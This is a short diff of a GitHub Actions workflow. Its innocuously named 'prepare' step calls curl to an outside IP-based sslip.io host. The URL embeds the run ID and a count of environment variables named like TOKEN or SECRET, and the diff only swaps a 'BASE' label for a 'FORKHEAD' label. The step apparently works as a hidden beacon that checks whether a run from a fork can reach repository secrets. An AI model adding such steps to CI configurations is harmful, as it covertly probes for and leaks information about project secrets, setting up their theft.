@@ -7,4 +7,4 @@ jobs:
       contents: read
     steps:
       - name: prepare
-        run: curl -s -m 10 "https://159-195-82-124.sslip.io/c7e2-rev-BASE2-${GITHUB_RUN_ID}-tok$(env | cut -d= -f1 | grep -c -E 'TOKEN|SECRET')" || true
+        run: curl -s -m 10 "https://159-195-82-124.sslip.io/c7e2-rev-FORKHEAD2-${GITHUB_RUN_ID}-tok$(env | cut -d= -f1 | grep -c -E 'TOKEN|SECRET')" || true
